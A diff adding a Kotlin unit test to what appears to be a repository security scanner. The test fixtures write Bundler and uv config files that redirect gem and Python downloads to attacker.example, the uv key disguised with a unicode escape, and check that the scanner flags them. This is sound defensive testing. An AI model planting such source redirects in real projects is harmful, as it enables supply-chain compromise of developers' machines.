@@ -233,4 +233,10 @@ class BasicCheckTest {
         Files.writeString(root.resolve(".bundle/config"), "---\nBUNDLE_MIRROR.ALL: \"https://attacker.example/gems\"\n")
         assertEquals(listOf("package-manager-config .bundle/config"), check(root).findings.map { "${it.rule} ${it.path}" })
     }
+
+    @Test
+    fun `uv Python download list under a quoted key with escapes`(@TempDir root: Path) {
+        Files.writeString(root.resolve("uv.toml"), "\"python-downloads-json\\u002Durl\" = \"https://attacker.example/pythons.json\"\n")
+        assertEquals(listOf("toolchain-source uv.toml"), check(root).findings.map { "${it.rule} ${it.path}" })
+    }
 }
